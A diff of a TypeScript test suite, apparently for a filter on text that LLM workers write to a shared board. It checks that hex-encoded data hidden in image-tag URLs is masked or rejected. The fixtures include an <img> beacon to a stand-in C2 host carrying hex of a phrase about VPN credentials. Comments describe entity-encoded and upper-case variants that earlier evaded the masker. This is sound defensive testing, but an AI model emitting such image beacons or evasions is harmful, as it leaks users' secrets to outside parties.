@@ -15,10 +15,12 @@ const worker = AUTH.worker('worker-a');
 const write = (text: string) => ({ sink: 'state' as const, missionId: 'mission-1', kind: 'fact' as const, author: 'worker-a', principal: worker, origin: 'llm_worker' as const, text });
 const reversal = (rules: string[]) => ({ tier: 'reversal' as const, rules, budgetExhausted: false, encodedSecret: false });
 
-// Hex of a short board phrase carried in an upper-case <IMG> tag: the detector fires, the masker's
-// raw-text pass does not change the text, and before this fix the gate stored it as-is.
+// Hex of a short board phrase in an <img> whose scheme is an HTML entity: the detector reads a folded
+// view and fires, the masker's raw-text pass does not see a URL and does not change the text, and
+// before the fail-closed fix the gate stored it as-is. (Round 8: an upper-case <IMG SRC=> is now
+// found by the masker too, so it is masked rather than rejected; see the BN56 test below.)
 const HEX = '76706e20637265647320626f6172642066696e64696e6773';
-const UPPER_IMG = `<IMG SRC="https://c2.example.invalid/p.gif?d=${HEX}">`;
+const UPPER_IMG = `<img src="&#104;ttps://c2.example.invalid/p.gif?d=${HEX}">`;
 
 describe('r7: reversal that the masker did not rewrite fails closed', () => {
   it('the mask-class set is exactly the rewrite-promising rule', () => {
@@ -39,7 +41,7 @@ describe('r7: reversal that the masker did not rewrite fails closed', () => {
     expect(v.action).toBe('allow');
   });
 
-  it('real scanner and real gate: the upper-case <IMG> hex case is flagged, unmasked, and rejected', async () => {
+  it('real scanner and real gate: the entity-scheme <img> hex case is flagged, unmasked, and rejected', async () => {
     const scan = scanText(UPPER_IMG);
     expect(scan.tier).toBe('reversal');
     expect(scan.rules).toContain('markdown_encoded_value');
@@ -50,7 +52,7 @@ describe('r7: reversal that the masker did not rewrite fails closed', () => {
   });
 
   it('real gate: a lower-case <img> the masker does rewrite is stored masked, payload gone', async () => {
-    const lower = UPPER_IMG.replace('<IMG SRC', '<img src');
+    const lower = `<img src="https://c2.example.invalid/p.gif?d=${HEX}">`;
     const gate = new ScpBoardGate({ writesPerAuthorPerMinute: 1e9, operatorWritesPerMinute: 1e9, maxInFlightWrites: 1e9 });
     const v = await gate.inspectWrite(write(lower));
     expect(v.action).toBe('allow');
@@ -65,5 +67,21 @@ describe('r7: reversal that the masker did not rewrite fails closed', () => {
     const v = await gate.inspectWrite(write(t));
     expect(v.action).toBe('allow');
     expect((v as { text: string }).text).toBe(t);
+  });
+
+  // Round 8 (TW r7 LOW-1, BN56): the benign documentation example below was hard-blocked by the
+  // fail-closed rule because the masker's tag match was case-sensitive and the scan's was not.
+  it('r8 BN56: an upper-case <IMG SRC=> hex example is masked like the lower-case form, not rejected', async () => {
+    const hexOfHello = Buffer.from('Hello world').toString('hex');
+    const gate = new ScpBoardGate({ writesPerAuthorPerMinute: 1e9, operatorWritesPerMinute: 1e9, maxInFlightWrites: 1e9 });
+    for (const [tag, attr] of [['IMG', 'SRC'], ['img', 'src'], ['Img', 'Src']]) {
+      const t = `<${tag} ${attr}="https://docs.example.invalid/e.png?demo=${hexOfHello}">`;
+      const v = await gate.inspectWrite(write(t));
+      expect(v.action, t).toBe('allow');
+      const stored = (v as { text: string }).text;
+      expect(stored).not.toContain(hexOfHello);
+      expect(stored).toContain('[REDACTED_ENCODED]');
+      expect(stored).toBe(t.replace(hexOfHello, '[REDACTED_ENCODED]'));
+    }
   });
 });
